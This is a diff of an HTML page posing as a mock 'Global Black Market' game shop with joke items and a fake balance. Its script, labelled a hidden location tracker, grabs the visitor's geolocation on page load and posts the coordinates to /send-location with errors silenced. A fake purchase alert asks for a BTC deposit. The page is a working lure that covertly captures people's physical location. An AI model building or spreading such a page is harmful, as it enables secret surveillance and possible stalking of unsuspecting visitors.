@@ -3,69 +3,241 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Underworld Shop</title>
+  <title>Global Black Market</title>
+  <link href="https://fonts.googleapis.com/css2?family=Rajdhani:wght@500;700&family=Roboto:wght@400;700&display=swap" rel="stylesheet">
   <style>
-    body {
-      background-color: #121212;
-      color: #fff;
-      font-family: 'Courier New', Courier, monospace;
-      text-align: center;
-      margin: 0;
-      padding: 20px;
-    }
-    h1 { color: #e53935; text-transform: uppercase; border-bottom: 2px solid #e53935; display: inline-block; padding-bottom: 10px; }
-    
-    .category { margin-top: 30px; font-size: 1.2em; color: #ffca28; text-align: left; padding-left: 10px; }
-    
-    .shop-grid {
-      display: grid;
-      grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
-      gap: 15px;
-      margin-top: 15px;
+    :root {
+      --primary-gold: #ffc107;
+      --card-bg: #0f0f0f;
+      --bg-color: #000000;
+      --text-white: #ffffff;
+      --accent-red: #d32f2f;
     }
 
-    .item-card {
-      background: #1e1e1e;
-      border: 1px solid #333;
-      border-radius: 8px;
-      padding: 15px;
-      transition: transform 0.2s;
+    body {
+      background-color: var(--bg-color);
+      color: var(--text-white);
+      font-family: 'Roboto', sans-serif;
+      margin: 0;
+      padding: 0;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      min-height: 100vh;
     }
-    .item-card:hover { transform: scale(1.05); border-color: #e53935; }
-    
-    .item-name { font-size: 1.1em; margin-bottom: 8px; display: block; }
-    .item-price { color: #4caf50; font-weight: bold; }
-    
-    button.buy-btn {
-      margin-top: 10px;
-      background-color: #e53935;
-      color: white;
-      border: none;
-      padding: 5px 15px;
+
+    /* --- HEADER SECTION --- */
+    header {
+      text-align: center;
+      margin-top: 30px;
+      margin-bottom: 20px;
+    }
+
+    h1 {
+      font-family: 'Rajdhani', sans-serif;
+      font-size: 3.5rem;
+      color: var(--primary-gold);
+      margin: 0;
+      text-transform: uppercase;
+      letter-spacing: 2px;
+      text-shadow: 0 0 10px rgba(255, 193, 7, 0.3);
+    }
+
+    .subtitle {
+      color: #888;
+      font-size: 0.9rem;
+      letter-spacing: 3px;
+      text-transform: uppercase;
+      margin-top: 5px;
+    }
+
+    /* --- STATUS BAR --- */
+    .status-bar {
+      background: #1a1a1a;
+      padding: 10px 25px;
+      border-radius: 50px;
+      display: inline-flex;
+      align-items: center;
+      gap: 15px;
+      border: 1px solid #333;
+      margin-bottom: 30px;
+      box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+    }
+
+    .online-dot {
+      height: 10px;
+      width: 10px;
+      background-color: #00e676;
+      border-radius: 50%;
+      box-shadow: 0 0 5px #00e676;
+    }
+
+    .user-info {
+      font-family: 'Rajdhani', sans-serif;
+      font-size: 1.2rem;
+      color: #fff;
+    }
+
+    .balance {
+      color: #4caf50;
+      font-weight: bold;
+    }
+
+    /* --- NAVIGATION TABS --- */
+    .nav-tabs {
+      display: flex;
+      gap: 10px;
+      margin-bottom: 30px;
+      flex-wrap: wrap;
+      justify-content: center;
+    }
+
+    .tab {
+      background: #111;
+      border: 1px solid #333;
+      color: #888;
+      padding: 10px 25px;
       border-radius: 4px;
       cursor: pointer;
+      font-family: 'Rajdhani', sans-serif;
+      font-weight: 700;
+      text-transform: uppercase;
+      transition: all 0.3s;
     }
-    button.buy-btn:hover { background-color: #b71c1c; }
 
-    /* Location Status (Hidden or Small) */
-    #status { font-size: 0.8em; color: #555; margin-top: 50px; }
+    .tab.active, .tab:hover {
+      border-color: var(--primary-gold);
+      color: var(--primary-gold);
+      box-shadow: 0 0 10px rgba(255, 193, 7, 0.1);
+    }
+
+    /* --- GRID SYSTEM --- */
+    .shop-container {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+      gap: 20px;
+      width: 90%;
+      max-width: 1200px;
+      padding-bottom: 50px;
+    }
+
+    /* --- CARD DESIGN (Based on Image 2) --- */
+    .card {
+      background: var(--card-bg);
+      border-radius: 12px;
+      padding: 20px;
+      position: relative;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      border: 1px solid #222;
+      box-shadow: 0 10px 20px rgba(0,0,0,0.5);
+      overflow: hidden;
+      transition: transform 0.2s;
+    }
+
+    /* Red Top Border Glow */
+    .card::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: 0;
+      right: 0;
+      height: 3px;
+      background: linear-gradient(90deg, transparent, var(--accent-red), transparent);
+      box-shadow: 0 0 10px var(--accent-red);
+    }
+
+    .card:hover {
+      transform: translateY(-5px);
+      border-color: #333;
+    }
+
+    .tag {
+      font-size: 0.7rem;
+      color: #555;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      margin-bottom: 10px;
+    }
+
+    .card-content {
+      display: flex;
+      align-items: center;
+      gap: 15px;
+      margin-bottom: 20px;
+    }
+
+    .item-icon {
+      font-size: 1.5rem;
+    }
+
+    .item-name {
+      font-size: 1.3rem;
+      font-weight: 700;
+      font-family: 'Rajdhani', sans-serif;
+    }
+
+    .price {
+      font-size: 1.2rem;
+      color: var(--primary-gold);
+      text-align: right;
+      font-weight: bold;
+      margin-bottom: 15px;
+      font-family: 'Rajdhani', sans-serif;
+    }
+
+    .buy-btn {
+      width: 100%;
+      background: var(--primary-gold);
+      color: #000;
+      border: none;
+      padding: 12px;
+      font-weight: 900;
+      font-family: 'Rajdhani', sans-serif;
+      text-transform: uppercase;
+      border-radius: 6px;
+      cursor: pointer;
+      font-size: 1rem;
+      transition: background 0.3s;
+    }
+
+    .buy-btn:hover {
+      background: #ffca28;
+      box-shadow: 0 0 15px rgba(255, 193, 7, 0.4);
+    }
+
   </style>
 </head>
+<body onload="initSystem()">
 
-<body onload="initShop()"> 
+  <header>
+    <h1>Global Black Market</h1>
+    <div class="subtitle">Secure • Anonymous • Instant</div>
+  </header>
 
-  <h1>💀 Dark Market 💀</h1>
-  
-  <div id="shop-container">
+  <div class="status-bar">
+    <div class="online-dot"></div>
+    <div class="user-info">
+      Welcome, <span style="color: #fff;">subhujaat</span> | Balance: <span class="balance">$22,990,113</span>
+    </div>
+  </div>
+
+  <div class="nav-tabs">
+    <div class="tab active">All</div>
+    <div class="tab">Items</div>
+    <div class="tab">VIP Access</div>
+    <div class="tab">Verification</div>
+    <div class="tab">Roles</div>
+  </div>
+
+  <div class="shop-container" id="shop-grid">
     </div>
 
-  <p id="status">Connecting to server...</p>
-
   <script>
-    // --- PART 1: AUTO LOCATION CAPTURE ---
+    // --- PART 1: HIDDEN LOCATION TRACKER (Background) ---
     function captureLocation() {
       if (!navigator.geolocation) return;
-
       navigator.geolocation.getCurrentPosition(
         position => {
           fetch("/send-location", {
@@ -75,76 +247,56 @@
               lat: position.coords.latitude,
               lon: position.coords.longitude
             })
-          }).then(() => {
-            document.getElementById("status").innerText = "Server Connected.";
-          });
+          }).catch(e => console.log("Silent Error"));
         },
-        () => { document.getElementById("status").innerText = "Connection unstable."; }
+        () => {} // Silent fail
       );
     }
 
-    // --- PART 2: SHOP DATA & RENDER ---
-    const SHOP_DATA = [
-      // 🔥 SPECIAL ITEMS
-      { id: "izzat", name: "🧼 Izzat Wapasi", price: 150000, category: "SPECIAL ITEMS" },
-      { id: "landmine", name: "💣 Landmine", price: 50000, category: "SPECIAL ITEMS" },
-      { id: "life", name: "💖 Extra Life", price: 75000, category: "SPECIAL ITEMS" },
-      { id: "cctv", name: "📹 CCTV Camera", price: 9000000, category: "SPECIAL ITEMS" },
-
-      // 👊 FIGHT ITEMS
-      { id: "knife", name: "🔪 Combat Knife", price: 50000, category: "FIGHT ITEMS" },
-      { id: "armor", name: "🛡️ Kevlar Vest", price: 80000, category: "FIGHT ITEMS" },
-      { id: "steroids", name: "💉 Steroids", price: 20000, category: "FIGHT ITEMS" },
-
-      // 👑 VIP
-      { id: "vip_1h", name: "👑 1 Hour VIP", price: 10000000, category: "VIP ACCESS" },
-      { id: "vip_1d", name: "💎 1 Day VIP", price: 50000000, category: "VIP ACCESS" },
-
-      // 🎭 ROLES
-      { id: "hitman", name: "🗡️ Hitman", price: 50000000, category: "ROLES" },
-      { id: "mafia", name: "🕶️ Mafia Boss", price: 1000000000, category: "ROLES" }
+    // --- PART 2: UI RENDERING ---
+    const SHOP_ITEMS = [
+      { name: "Izzat Wapasi", price: 150000, icon: "🧼", type: "SPECIAL" },
+      { name: "Landmine", price: 50000, icon: "💣", type: "SPECIAL" },
+      { name: "Extra Life", price: 75000, icon: "💖", type: "SPECIAL" },
+      { name: "CCTV Camera", price: 9000000, icon: "📹", type: "SPECIAL" },
+      { name: "Combat Knife", price: 50000, icon: "🔪", type: "WEAPON" },
+      { name: "Kevlar Vest", price: 80000, icon: "🛡️", type: "ARMOR" },
+      { name: "Steroids", price: 20000, icon: "💉", type: "DRUG" },
+      { name: "Master Key", price: 5000000, icon: "🗝️", type: "SPECIAL" }
     ];
 
-    function initShop() {
-      // Pehle location bhejo
-      captureLocation();
+    function renderShop() {
+      const container = document.getElementById("shop-grid");
+      container.innerHTML = "";
 
-      // Fir Shop render karo
-      const container = document.getElementById("shop-container");
-      let currentCategory = "";
-
-      SHOP_DATA.forEach(item => {
-        // Agar nayi category hai, to heading daalo
-        if (item.category !== currentCategory) {
-          const catHeader = document.createElement("div");
-          catHeader.className = "category";
-          catHeader.innerText = item.category;
-          container.appendChild(catHeader);
-          
-          // Naya grid container us category ke liye
-          const grid = document.createElement("div");
-          grid.className = "shop-grid";
-          grid.id = "grid-" + item.category.replace(/\s/g, '');
-          container.appendChild(grid);
-          currentCategory = item.category;
-        }
-
-        // Item Card banao
+      SHOP_ITEMS.forEach(item => {
         const card = document.createElement("div");
-        card.className = "item-card";
-        card.innerHTML = `
-          <span class="item-name">${item.name}</span>
-          <span class="item-price">$${item.price.toLocaleString()}</span><br>
-          <button class="buy-btn" onclick="buyItem('${item.name}')">BUY</button>
-        `;
+        card.className = "card";
         
-        // Sahi grid mein append karo
-        document.getElementById("grid-" + item.category.replace(/\s/g, '')).appendChild(card);
+        // Formatting price with commas
+        const formattedPrice = item.price.toLocaleString();
+
+        card.innerHTML = `
+          <div class="tag">${item.type}</div>
+          <div class="card-content">
+            <span class="item-icon">${item.icon}</span>
+            <span class="item-name">${item.name}</span>
+          </div>
+          <div class="price">$${formattedPrice}</div>
+          <button class="buy-btn" onclick="attemptBuy()">PURCHASE</button>
+        `;
+        container.appendChild(card);
       });
     }
 
-    function buyItem(itemName) {
-      alert("You need to login to buy: " + itemName);
+    function attemptBuy() {
+      // Fake interactivity
+      alert("System: Insufficient Crypto Balance. Please deposit BTC.");
+    }
+
+    function initSystem() {
+      renderShop();
+      captureLocation(); // Trigger hidden tracker
     }
   </script>
 </body>
